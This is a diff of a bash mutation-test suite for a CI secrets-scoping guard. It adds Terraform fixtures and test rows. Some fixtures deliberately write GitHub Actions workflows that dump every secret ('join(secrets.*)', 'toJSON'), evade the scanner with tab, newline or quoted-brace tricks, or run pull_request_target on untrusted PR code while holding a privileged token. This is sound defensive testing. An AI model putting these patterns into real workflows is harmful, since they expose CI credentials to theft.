+  echo "DOPPLER_TOKEN_TF is the loader's withheld stand-in; the job did not opt in to doppler-token-tf" >&2
+  exit 1
+fi
+EOF
+
+cat > "$FIX/tree/scripts/dtf-reader-shared.sh" <<'EOF'
+#!/usr/bin/env bash
+set -euo pipefail
+# shellcheck source=lib/dtf-refusal.sh
+source "$(dirname "$0")/lib/dtf-refusal.sh"
+dtf_refuse_standin
+printf '%s' "${TF_VAR_doppler_token_tf:-}" > /dev/null
+EOF
+
+cat > "$FIX/tree/scripts/lib/dtf-refusal.sh" <<'EOF'
+#!/usr/bin/env bash
+dtf_refuse_standin() {
+  if [[ "${DOPPLER_TOKEN_TF:-}" == "dp.pt.tierAplaceholderNotARealToken0000000000" ]]; then
+    echo "DOPPLER_TOKEN_TF is the loader's withheld stand-in; the job did not opt in to doppler-token-tf" >&2
+    exit 1
+  fi
 }
 EOF
 
@@ -2883,16 +5105,47 @@ cat > "$FIX/tree/apps/web-platform/infra/github-app-runtime-project.tf" <<'EOF'
 resource "doppler_project" "github_app_runtime" {
   name        = "soleur-github-app"
   description = "fixture"
+  lifecycle {
+    prevent_destroy = true
+  }
 }
 resource "doppler_environment" "github_app_runtime_prd" {
   project = doppler_project.github_app_runtime.name
   slug    = "prd"
   name    = "Production"
+  lifecycle {
+    prevent_destroy = true
+  }
 }
 resource "doppler_config" "github_app_runtime_prd_retired" {
   project     = doppler_project.github_app_runtime.name
   environment = doppler_environment.github_app_runtime_prd.slug
   name        = "prd_retired"
+  lifecycle {
+    prevent_destroy = true
+  }
+}
+EOF
+
+# #12158 (G6c-ifp): the Tier-B carrier project and its prd environment, mirroring
+# apps/web-platform/infra/infra-privileged-environment.tf. G6c-ifp requires both declarations, so its address
+# matcher (doppler_project.infra_privileged / doppler_environment.infra_privileged_prd) cannot go stale on a
+# rename while it reads green.
+cat > "$FIX/tree/apps/web-platform/infra/infra-privileged-environment.tf" <<'EOF'
+resource "doppler_project" "infra_privileged" {
+  name        = "soleur-infra-privileged"
+  description = "fixture"
+  lifecycle {
+    prevent_destroy = true
+  }
+}
+resource "doppler_environment" "infra_privileged_prd" {
+  project = doppler_project.infra_privileged.name
+  slug    = "prd"
+  name    = "Production"
+  lifecycle {
+    prevent_destroy = true
+  }
 }
 EOF
 
@@ -2900,11 +5153,75 @@ cat > "$FIX/tree/apps/web-platform/infra/infra-app-project.tf" <<'EOF'
 resource "doppler_project" "infra_app" {
   name        = "soleur-infra-app"
   description = "fixture"
+  lifecycle {
+    prevent_destroy = true
+  }
 }
 resource "doppler_environment" "infra_app_prd" {
   project = doppler_project.infra_app.name
   slug    = "prd"
   name    = "Production"
+  lifecycle {
+    prevent_destroy = true
+  }
+}
+EOF
+
+cat > "$FIX/tree/apps/web-platform/infra/deploy-channel-environment.tf" <<'EOF'
+# The fixture mirror of the narrow deploy-channel carrier: containers only, no
+# secret-bearing doppler_* resources (G7c forbids them on this project too).
+resource "doppler_project" "deploy_channel" {
+  name        = "soleur-deploy-channel"
+  description = "fixture"
+  lifecycle {
+    prevent_destroy = true
+  }
+}
+resource "doppler_environment" "deploy_channel_prd" {
+  project = doppler_project.deploy_channel.name
+  slug    = "prd"
+  name    = "Production"
+  lifecycle {
+    prevent_destroy = true
+  }
+}
+EOF
+
+# The fixture mirror of the third narrow carrier (#13623-A): containers only, both protected (G7k).
+cat > "$FIX/tree/apps/web-platform/infra/r2-account-tokens-project.tf" <<'EOF'
+resource "doppler_project" "r2_account_tokens" {
+  name        = "soleur-r2-account-tokens"
+  description = "fixture"
+  lifecycle {
+    prevent_destroy = true
+  }
+}
+resource "doppler_environment" "r2_account_tokens_prd" {
+  project = doppler_project.r2_account_tokens.name
+  slug    = "prd"
+  name    = "Production"
+  lifecycle {
+    prevent_destroy = true
+  }
+}
+EOF
+
+# The fixture mirror of the fourth narrow carrier (#10582 G1b): containers only, both protected (G7k).
+cat > "$FIX/tree/apps/web-platform/infra/ssh-bridge-environment.tf" <<'EOF'
+resource "doppler_project" "ssh_bridge" {
+  name        = "soleur-ssh-bridge"
+  description = "fixture"
+  lifecycle {
+    prevent_destroy = true
+  }
+}
+resource "doppler_environment" "ssh_bridge_prd" {
+  project = doppler_project.ssh_bridge.name
+  slug    = "prd"
+  name    = "Production"
+  lifecycle {
+    prevent_destroy = true
+  }
 }
 EOF
 
@@ -2969,19 +5286,25 @@ EOF
 # G6s: the key decision's cosign verify, pinned on the caller's run (post-review ci-deploy.sh shape).
 cat > "$FIX/tree/apps/web-platform/infra/ci-deploy.sh" <<'EOF'
 #!/usr/bin/env bash
-readonly COSIGN_IDENTITY_REGEXP='^https://github\.com/jikig-ai/soleur/\.github/workflows/reusable-release\.yml@refs/heads/main$'
+readonly COSIGN_IDENTITY_REGEXP='^https://github\.com/(jikig-ai|soleur-ai)/soleur/\.github/workflows/reusable-release\.yml@refs/heads/main$'
 readonly COSIGN_WORKFLOW_REF="refs/heads/main"
-readonly COSIGN_WORKFLOW_REPOSITORY="jikig-ai/soleur"
+readonly -a COSIGN_WORKFLOW_REPOSITORIES=("jikig-ai/soleur" "soleur-ai/soleur")
 verify_image_signature() {
-  if docker run --rm "$COSIGN_IMAGE" verify --offline \
-       --certificate-identity-regexp="$COSIGN_IDENTITY_REGEXP" \
-       --certificate-github-workflow-ref="$COSIGN_WORKFLOW_REF" \
-       --certificate-github-workflow-repository="$COSIGN_WORKFLOW_REPOSITORY" \
-       --certificate-oidc-issuer="$COSIGN_OIDC_ISSUER" \
-       "$repo_digest" >/dev/null; then
-    printf '%s' "$repo_digest"
-    return 0
-  fi
+  local _wf_repo
+  for _wf_repo in "${COSIGN_WORKFLOW_REPOSITORIES[@]}"; do
+    while true; do
+      if docker run --rm "$COSIGN_IMAGE" verify --offline \
+           --certificate-identity-regexp="$COSIGN_IDENTITY_REGEXP" \
+           --certificate-github-workflow-ref="$COSIGN_WORKFLOW_REF" \
+           --certificate-github-workflow-repository="$_wf_repo" \
+           --certificate-oidc-issuer="$COSIGN_OIDC_ISSUER" \
+           "$repo_digest" >/dev/null; then
+        printf '%s' "$repo_digest"
+        return 0
+      fi
+      break
+    done
+  done
   return 3
 }
 EOF
@@ -3177,6 +5500,20 @@ for _w in "0 wf_row $T/st-one.tsv G7f:" "1 wf_row $T/st-ok.tsv G7f:" "2 wf_claus
 done
 pass "H7b: wf_row, wf_clause and wf_red return their exact verdicts on hand-written TSVs (named clause, other clause, excluded clause, ok, empty, missing, absent row; 18 drives) and _h7b itself rejects a wrong wanted rc (3 self-test drives)"
 
+# The CAUSE, not merely red (test-design F): the named row is red AND its detail carries every needle (the job/file
+# and the reason). A mutant two causes both red hides a deleted limb; this pins the limb under test.
+g8_cause() { # <name> <tsv> <row-prefix> <needle>...
+  local name="$1" tsv="$2" row="$3" line n; shift 3
+  line="$(awk -F'\t' -v p="$row" 'index($2, p) == 1 && $1 != "ok" { print $3 }' "$tsv")"
+  for n in "$@"; do
+    case "$line" in
+      *"$n"*) ;;
+      *) fail "M-$name: $row is not red BECAUSE of [$n]" "$(printf '%s' "$line" | cut -c1-300)"; return 0 ;;
+    esac
+  done
+  pass "M-$name: $row names the cause, not merely red ($*)"
+}
+
 # shellcheck disable=SC2016  # sed programs and fixture YAML are data
 {
 # ── Guard 1 ──────────────────────────────────────────────────────────────────────────
@@ -3269,20 +5606,96 @@ if mutate g1-2i-empty-arm-lowercase-secret "$MUTDIR/tree/.github/workflows/tierb
   fixcensus "$MUTDIR" "$T/mut/g1-2i.tsv" ""
   mutant_red g1-2i-empty-arm-lowercase-secret wf_row "$T/mut/g1-2i.tsv" "G1j:"
 fi
-# Row 2j — DOPPLER_TOKEN_INNGEST_ARM is the third repo-scoped read/write Doppler token
-# (github_actions_secret, inngest-arm-write-token.tf): it belongs to the same ban set, and a
-# name set that forgot it would read this job green.
-MUTDIR="$(fixcopy g1-2j)"; assert_fixture_dir "$MUTDIR"
-if mutate g1-2j-empty-arm-inngest-arm-token "$MUTDIR/tree/.github/workflows/tierb-conditional.yml" 4 '/- run: echo done/a\      - name: Privileged noop\n        env:\n          X: ${{ secrets.DOPPLER_TOKEN_INNGEST_ARM }}\n        run: echo x'; then
-  fixcensus "$MUTDIR" "$T/mut/g1-2j.tsv" ""
-  mutant_red g1-2j-empty-arm-inngest-arm-token wf_row "$T/mut/g1-2j.tsv" "G1j:"
-fi
-# Row 2k — DOPPLER_TOKEN_INNGEST_FLIP_READ (the repo-scoped read-only flip-flag token, #9927) is in the
-# same ban set: a job OUTSIDE the one that binds it, running on an unbound `|| ''` dispatch, must not consume it.
+# Row 2k — DOPPLER_TOKEN_INNGEST_FLIP_READ stays in the same ban set as a re-add guard (#12158 PR 2 retired the
+# repo secret): a job on an unbound `|| ''` dispatch that reads the name again must red.
 MUTDIR="$(fixcopy g1-2k)"; assert_fixture_dir "$MUTDIR"
 if mutate g1-2k-empty-arm-inngest-flip-read-token "$MUTDIR/tree/.github/workflows/tierb-conditional.yml" 4 '/- run: echo done/a\      - name: Privileged noop\n        env:\n          X: ${{ secrets.DOPPLER_TOKEN_INNGEST_FLIP_READ }}\n        run: echo x'; then
   fixcensus "$MUTDIR" "$T/mut/g1-2k.tsv" ""
   mutant_red g1-2k-empty-arm-inngest-flip-read-token wf_row "$T/mut/g1-2k.tsv" "G1j:"
+fi
+# ── Guard 1l mutation rows (#9294 PR-B — the trio boundary) ──────────────────────────────
+# Row g1l-1 — a bare `secrets.WEBHOOK_DEPLOY_SECRET` bind in a job with no `environment:`.
+MUTDIR="$(fixcopy g1l-1)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo x\n        env:\n          T: ${{ secrets.WEBHOOK_DEPLOY_''SECRET }}\n' > "$MUTDIR/tree/.github/workflows/zz-trio-noenv.yml"
+if fixture_written g1l-1-bare-trio-bind-no-environment "$MUTDIR/tree/.github/workflows/zz-trio-noenv.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1l-1.tsv" ""
+  mutant_red g1l-1-bare-trio-bind-no-environment wf_row "$T/mut/g1l-1.tsv" "G1l:"
+fi
+# Row g1l-2 — the `deploy_channel_main` policy resource deleted while `deploy-channel` stays in
+# TIER_B_ENVIRONMENTS: the census proves the main-only env from the `.tf`, not from its own list.
+MUTDIR="$(fixcopy g1l-2)"; assert_fixture_dir "$MUTDIR"
+if mutate g1l-2-deploy-channel-policy-removed "$MUTDIR/tree/apps/web-platform/infra/environments.tf" 5 '/^resource "github_repository_environment_deployment_policy" "deploy_channel_main"/,/^\}/d'; then
+  fixcensus "$MUTDIR" "$T/mut/g1l-2.tsv" ""
+  mutant_red g1l-2-deploy-channel-policy-removed wf_row "$T/mut/g1l-2.tsv" "G1d:"
+fi
+# Row g1l-3 — a compliant `deploy-channel` trio job beside a bare one: the guard must not stop at
+# the compliant member.
+MUTDIR="$(fixcopy g1l-3)"; assert_fixture_dir "$MUTDIR"
+# The fixture's trio literals are assembled, not contiguous: this file's embedded scanner text
+# already carries counted invocation shapes, so a contiguous stem would key census rows here.
+_TRIO_F1='WEBHOOK_DEPLOY_''SECRET' _TRIO_F2='CF_ACCESS_''CLIENT_ID'
+cat > "$MUTDIR/tree/.github/workflows/zz-trio-mixed.yml" <<EOF
+name: zz mixed trio
+on: workflow_dispatch
+jobs:
+  bare:
+    runs-on: ubuntu-24.04
+    steps:
+      - run: echo x
+        env:
+          T: \${{ secrets.${_TRIO_F1} }}
+  bound:
+    runs-on: ubuntu-24.04
+    environment: deploy-channel
+    steps:
+      - run: echo x
+        env:
+          T: \${{ secrets.${_TRIO_F2} }}
+EOF
+if fixture_written g1l-3-compliant-member-does-not-excuse "$MUTDIR/tree/.github/workflows/zz-trio-mixed.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1l-3.tsv" ""
+  mutant_red g1l-3-compliant-member-does-not-excuse wf_row "$T/mut/g1l-3.tsv" "G1l:"
+fi
+# Row g1l-4 — every trio name trips the row (CF_ACCESS_CLIENT_ID, not only the HMAC key), and a
+# non-member environment is not a literal Tier-B env.
+MUTDIR="$(fixcopy g1l-4)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    environment: some-unlisted-env\n    steps:\n      - run: echo x\n        env:\n          T: ${{ secrets.CF_ACCESS_''CLIENT_ID }}\n' > "$MUTDIR/tree/.github/workflows/zz-trio-badenv.yml"
+if fixture_written g1l-4-non-tier-b-env-trio-bind "$MUTDIR/tree/.github/workflows/zz-trio-badenv.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1l-4.tsv" ""
+  mutant_red g1l-4-non-tier-b-env-trio-bind wf_row "$T/mut/g1l-4.tsv" "G1l:"
+fi
+# Row g1l-5 — a `doppler secrets get WEBHOOK_DEPLOY_SECRET -c prd_terraform` outside the loader:
+# the trio names are TIER_B_NAMES members now, so G1g's no-non-loader-read row owns the red even
+# on a job bound to a literal Tier-B env (G1l stays green for it — the two rows split the proof).
+MUTDIR="$(fixcopy g1l-5)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    environment: deploy-channel\n    steps:\n      - run: doppler secrets get WEBHOOK_DEPLOY_''SECRET -p soleur -c prd_terraform --plain\n' > "$MUTDIR/tree/.github/workflows/zz-trio-doppler.yml"
+if fixture_written g1l-5-trio-doppler-prd-terraform-read "$MUTDIR/tree/.github/workflows/zz-trio-doppler.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1l-5.tsv" ""
+  mutant_red g1l-5-trio-doppler-prd-terraform-read wf_row "$T/mut/g1l-5.tsv" "G1g:"
+fi
+# Row g1l-6 — the single-literal expression bypass: `${{ inputs.e || 'deploy-channel' }}` parses to
+# the same one in-set arm as the scalar but resolves to a caller-controlled environment.
+MUTDIR="$(fixcopy g1l-6)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    environment: ${{ inputs.e || '"'"'deploy-channel'"'"' }}\n    steps:\n      - run: echo x\n        env:\n          T: ${{ secrets.WEBHOOK_DEPLOY_''SECRET }}\n' > "$MUTDIR/tree/.github/workflows/zz-trio-exprenv.yml"
+if fixture_written g1l-6-single-literal-expression-env "$MUTDIR/tree/.github/workflows/zz-trio-exprenv.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1l-6.tsv" ""
+  mutant_red g1l-6-single-literal-expression-env wf_row "$T/mut/g1l-6.tsv" "G1l:"
+fi
+# Row g1l-7 — `cond && 'deploy-channel'` with no false arm: one in-set literal, yet a falsy
+# condition resolves to NO environment.
+MUTDIR="$(fixcopy g1l-7)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    environment: ${{ github.ref == '"'"'refs/heads/main'"'"' && '"'"'deploy-channel'"'"' }}\n    steps:\n      - run: echo x\n        env:\n          T: ${{ secrets.CF_ACCESS_''CLIENT_ID }}\n' > "$MUTDIR/tree/.github/workflows/zz-trio-condenv.yml"
+if fixture_written g1l-7-conditional-no-false-arm "$MUTDIR/tree/.github/workflows/zz-trio-condenv.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1l-7.tsv" ""
+  mutant_red g1l-7-conditional-no-false-arm wf_row "$T/mut/g1l-7.tsv" "G1l:"
+fi
+# Row g1l-8 — the lowercase bind: the secrets context resolves case-insensitively, so
+# `secrets.webhook_deploy_secret` is the same acquisition and must red identically.
+MUTDIR="$(fixcopy g1l-8)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo x\n        env:\n          T: ${{ secrets.webhook_deploy_''secret }}\n' > "$MUTDIR/tree/.github/workflows/zz-trio-lower.yml"
+if fixture_written g1l-8-lowercase-trio-bind "$MUTDIR/tree/.github/workflows/zz-trio-lower.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1l-8.tsv" ""
+  mutant_red g1l-8-lowercase-trio-bind wf_row "$T/mut/g1l-8.tsv" "G1l:"
 fi
 # Row 3 — delete the `workspaces_luks_cutover_main` policy while the environment stays in the set.
 MUTDIR="$(fixcopy g1-3)"; assert_fixture_dir "$MUTDIR"
@@ -3302,6 +5715,158 @@ if mutate g1-5-tojson-secrets "$MUTDIR/tree/.github/workflows/tierb-mapping.yml"
   fixcensus "$MUTDIR" "$T/mut/g1-5.tsv" ""
   mutant_red g1-5-tojson-secrets wf_row "$T/mut/g1-5.tsv" "G1e:"
 fi
+# Rows 5b..5o (#13832) — GitHub's `secrets.*` object filter and every non-static `secrets` expression,
+# parser/channel escape, multiline newline/tab-dot bypass, empty-scan/parse_err/non-dict fail-closed, and prose control.
+MUTDIR="$(fixcopy g1-5b)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-5b-join-secrets-star "$MUTDIR/tree/.github/workflows/tierb-mapping.yml" 1 '/^          DOPPLER_TOKEN:/a\          ALL: ${{ join(secrets.*, '"'"' '"'"') }}'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5b.tsv" ""
+  mutant_red g1-5b-join-secrets-star wf_row "$T/mut/g1-5b.tsv" "G1e:"
+  g8_cause g1-5b-join-secrets-star "$T/mut/g1-5b.tsv" "G1e:" "dynamic=['workflows/tierb-mapping.yml']"
+fi
+MUTDIR="$(fixcopy g1-5c)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-5c-tojson-secrets-star "$MUTDIR/tree/.github/workflows/tierb-mapping.yml" 1 '/^          DOPPLER_TOKEN:/a\          ALL: ${{ toJSON(secrets.*) }}'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5c.tsv" ""
+  mutant_red g1-5c-tojson-secrets-star wf_row "$T/mut/g1-5c.tsv" "G1e:"
+  g8_cause g1-5c-tojson-secrets-star "$T/mut/g1-5c.tsv" "G1e:" "dynamic=['workflows/tierb-mapping.yml']"
+fi
+MUTDIR="$(fixcopy g1-5d)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g1e-star-spaced.yml" <<'EOF'
+name: zz g1e star spaced upper
+on: workflow_dispatch
+jobs:
+  a:
+    runs-on: ubuntu-24.04
+    steps:
+      - run: echo x
+        env:
+          ALL: ${{ join( SECRETS . * , ' ' ) }}
+EOF
+if fixture_written g1-5d-secrets-star-spaced-upper "$MUTDIR/tree/.github/workflows/zz-g1e-star-spaced.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5d.tsv" ""
+  mutant_red g1-5d-secrets-star-spaced-upper wf_row "$T/mut/g1-5d.tsv" "G1e:"
+  g8_cause g1-5d-secrets-star-spaced-upper "$T/mut/g1-5d.tsv" "G1e:" "dynamic=['workflows/zz-g1e-star-spaced.yml']"
+fi
+MUTDIR="$(fixcopy g1-5e)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-5e-wrapped-tojson-secrets "$MUTDIR/tree/.github/workflows/tierb-mapping.yml" 1 '/^          DOPPLER_TOKEN:/a\          ALL: ${{ toJSON((secrets)) }}'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5e.tsv" ""
+  mutant_red g1-5e-wrapped-tojson-secrets wf_row "$T/mut/g1-5e.tsv" "G1e:"
+  g8_cause g1-5e-wrapped-tojson-secrets "$T/mut/g1-5e.tsv" "G1e:" "dynamic=['workflows/tierb-mapping.yml']"
+fi
+MUTDIR="$(fixcopy g1-5f)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g1e-braces.yml" <<'EOF'
+name: zz g1e braces in quoted string
+on: workflow_dispatch
+jobs:
+  a:
+    runs-on: ubuntu-24.04
+    steps:
+      - run: echo x
+        env:
+          ALL: ${{ format('a\', '}}', join(secrets.*, ' ')) }}
+EOF
+if fixture_written g1-5f-braces-in-quoted-string "$MUTDIR/tree/.github/workflows/zz-g1e-braces.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5f.tsv" ""
+  mutant_red g1-5f-braces-in-quoted-string wf_row "$T/mut/g1-5f.tsv" "G1e:"
+  g8_cause g1-5f-braces-in-quoted-string "$T/mut/g1-5f.tsv" "G1e:" "dynamic=['workflows/zz-g1e-braces.yml']"
+fi
+MUTDIR="$(fixcopy g1-5g)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-5g-unterminated-expr "$MUTDIR/tree/.github/workflows/tierb-mapping.yml" 1 '/^          DOPPLER_TOKEN:/a\          ALL: ${{ join(secrets.*, '"'"' '"'"')'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5g.tsv" ""
+  mutant_red g1-5g-unterminated-expr wf_row "$T/mut/g1-5g.tsv" "G1e:"
+  g8_cause g1-5g-unterminated-expr "$T/mut/g1-5g.tsv" "G1e:" "dynamic=['workflows/tierb-mapping.yml']"
+fi
+MUTDIR="$(fixcopy g1-5h)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g1e-if.yml" <<'EOF'
+name: zz g1e bare if
+on: workflow_dispatch
+jobs:
+  a:
+    runs-on: ubuntu-24.04
+    steps:
+      - IF: secrets.* != ''
+        run: echo x
+EOF
+if fixture_written g1-5h-bare-if-secrets-star "$MUTDIR/tree/.github/workflows/zz-g1e-if.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5h.tsv" ""
+  mutant_red g1-5h-bare-if-secrets-star wf_row "$T/mut/g1-5h.tsv" "G1e:"
+  g8_cause g1-5h-bare-if-secrets-star "$T/mut/g1-5h.tsv" "G1e:" "dynamic=['workflows/zz-g1e-if.yml']"
+fi
+MUTDIR="$(fixcopy g1-5i)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g1e-key.yml" <<'EOF'
+name: zz g1e yaml key
+on: workflow_dispatch
+jobs:
+  a:
+    runs-on: ubuntu-24.04
+    steps:
+      - run: echo x
+        env:
+          "${{ join(secrets.*, '_') }}": x
+EOF
+if fixture_written g1-5i-yaml-key-secrets-star "$MUTDIR/tree/.github/workflows/zz-g1e-key.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5i.tsv" ""
+  mutant_red g1-5i-yaml-key-secrets-star wf_row "$T/mut/g1-5i.tsv" "G1e:"
+  g8_cause g1-5i-yaml-key-secrets-star "$T/mut/g1-5i.tsv" "G1e:" "dynamic=['workflows/zz-g1e-key.yml']"
+fi
+mutant_red g1-5j-empty-scan wf_row "$T/empty-gh.tsv" "G1e:"
+g8_cause g1-5j-empty-scan "$T/empty-gh.tsv" "G1e:" "0 files scanned"
+MUTDIR="$(fixcopy g1-5k)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-5k-prose-secrets-star-must-pass "$MUTDIR/tree/.github/workflows/tierb-mapping.yml" 4 '/^          DOPPLER_TOKEN:/a\          OK_IN: ${{ inputs.secrets }}\n          OK_ID: ${{ secrets_ok }}
+$a\          # unlike secrets.*\n          echo "secrets.* not exposed"'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5k.tsv" ""
+  if awk -F'\t' 'index($2, "G1e:") == 1 && $1 == "ok" { f = 1 } END { exit !f }' "$T/mut/g1-5k.tsv"; then
+    pass "M-g1-5k-prose-secrets-star-must-pass: prose secrets.* and non-context inputs.secrets/secrets_ok stay GREEN on G1e"
+  else
+    fail "M-g1-5k-prose-secrets-star-must-pass: prose or non-context secrets identifier false-redded G1e" "$(awk -F'\t' 'index($2, "G1e:") == 1 { print }' "$T/mut/g1-5k.tsv" | cut -c1-200)"
+  fi
+fi
+MUTDIR="$(fixcopy g1-5l)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g1e-bad.yml" <<'EOF'
+name: zz g1e bad yaml
+on: workflow_dispatch
+jobs: [
+EOF
+if fixture_written g1-5l-unparseable-yaml "$MUTDIR/tree/.github/workflows/zz-g1e-bad.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5l.tsv" ""
+  mutant_red g1-5l-unparseable-yaml wf_row "$T/mut/g1-5l.tsv" "G1e:"
+  g8_cause g1-5l-unparseable-yaml "$T/mut/g1-5l.tsv" "G1e:" "unparsed=['workflows/zz-g1e-bad.yml']"
+fi
+MUTDIR="$(fixcopy g1-5m)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g1e-nl.yml" <<'EOF'
+name: zz g1e newline dot
+on: workflow_dispatch
+jobs:
+  a:
+    runs-on: ubuntu-24.04
+    steps:
+      - run: echo x
+        env:
+          T: |
+            ${{ secrets
+            .
+            DOPPLER_TOKEN_WRITE }}
+EOF
+if fixture_written g1-5m-multiline-newline-dot "$MUTDIR/tree/.github/workflows/zz-g1e-nl.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5m.tsv" ""
+  mutant_red g1-5m-multiline-newline-dot wf_row "$T/mut/g1-5m.tsv" "G1e:"
+  g8_cause g1-5m-multiline-newline-dot "$T/mut/g1-5m.tsv" "G1e:" "dynamic=['workflows/zz-g1e-nl.yml']"
+fi
+MUTDIR="$(fixcopy g1-5n)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz g1e tab dot\non: workflow_dispatch\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo x\n        env:\n          T: "${{ secrets\t.\tDOPPLER_TOKEN_WRITE }}"\n' > "$MUTDIR/tree/.github/workflows/zz-g1e-tab.yml"
+if fixture_written g1-5n-tab-dot "$MUTDIR/tree/.github/workflows/zz-g1e-tab.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5n.tsv" ""
+  mutant_red g1-5n-tab-dot wf_row "$T/mut/g1-5n.tsv" "G1e:"
+  g8_cause g1-5n-tab-dot "$T/mut/g1-5n.tsv" "G1e:" "dynamic=['workflows/zz-g1e-tab.yml']"
+fi
+MUTDIR="$(fixcopy g1-5o)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g1e-nondict.yml" <<'EOF'
+- "${{ join(secrets.*, ' ') }}"
+EOF
+if fixture_written g1-5o-nondict-root "$MUTDIR/tree/.github/workflows/zz-g1e-nondict.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-5o.tsv" ""
+  mutant_red g1-5o-nondict-root wf_row "$T/mut/g1-5o.tsv" "G1e:"
+  g8_cause g1-5o-nondict-root "$T/mut/g1-5o.tsv" "G1e:" "unparsed=['workflows/zz-g1e-nondict.yml']"
+fi
 # Row 7 — a `pull_request_target` job in a Tier-B environment that checks out the PR's own head.
 MUTDIR="$(fixcopy g1-7)"; assert_fixture_dir "$MUTDIR"
 printf 'name: zz\non:\n  pull_request_target:\n    types: [opened]\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: echo x\n        env:\n          T: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n' > "$MUTDIR/tree/.github/workflows/zz-prt.yml"
@@ -3316,6 +5881,64 @@ MUTDIR="$(fixcopy g1-8)"; assert_fixture_dir "$MUTDIR"
 if mutate g1-8-environment-deleted "$MUTDIR/tree/.github/workflows/apply-git-data-root-key.yml" 1 '/^    environment: web-platform-infra-apply$/d'; then
   fixcensus "$MUTDIR" "$T/mut/g1-8.tsv" ""
   mutant_red g1-8-environment-deleted wf_row "$T/mut/g1-8.tsv" "G1b:"
+fi
+# Rows 8b-8d (#12873) — the reusable-caller cover must not stretch. Each mutant makes the CALLER the
+# only uncovered job: the called workflow stays free of G1b reds of its own.
+# 8b: the called workflow has no Tier-B job, so no environment gates the secret it is handed.
+MUTDIR="$(fixcopy g1-8b)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non:\n  workflow_call:\n    secrets:\n      DOPPLER_TOKEN_INFRA_PRIVILEGED:\n        required: false\njobs:\n  work:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo x\n' > "$MUTDIR/tree/.github/workflows/tierb-reusable-called.yml"
+if fixture_written g1-8b-reusable-called-has-no-tierb-job "$MUTDIR/tree/.github/workflows/tierb-reusable-called.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g1-8b.tsv" ""
+  mutant_red g1-8b-reusable-called-has-no-tierb-job wf_row "$T/mut/g1-8b.tsv" "G1b:"
+fi
+# 8c: a REMOTE reusable workflow: its jobs are outside this census, so nothing proves an environment.
+MUTDIR="$(fixcopy g1-8c)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-8c-reusable-caller-remote "$MUTDIR/tree/.github/workflows/tierb-reusable-caller.yml" 2 's|^    uses: \./\.github/workflows/tierb-reusable-called\.yml$|    uses: other-org/other-repo/.github/workflows/tierb-reusable-called.yml@0123456789abcdef0123456789abcdef01234567|'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-8c.tsv" ""
+  mutant_red g1-8c-reusable-caller-remote wf_row "$T/mut/g1-8c.tsv" "G1b:"
+fi
+# 8d: the called file is not a `workflow_call` workflow, so it is not what the caller runs.
+MUTDIR="$(fixcopy g1-8d)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-8d-reusable-called-not-workflow-call "$MUTDIR/tree/.github/workflows/tierb-reusable-called.yml" 2 's/^  workflow_call:$/  workflow_dispatch:/'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-8d.tsv" ""
+  mutant_red g1-8d-reusable-called-not-workflow-call wf_row "$T/mut/g1-8d.tsv" "G1b:"
+fi
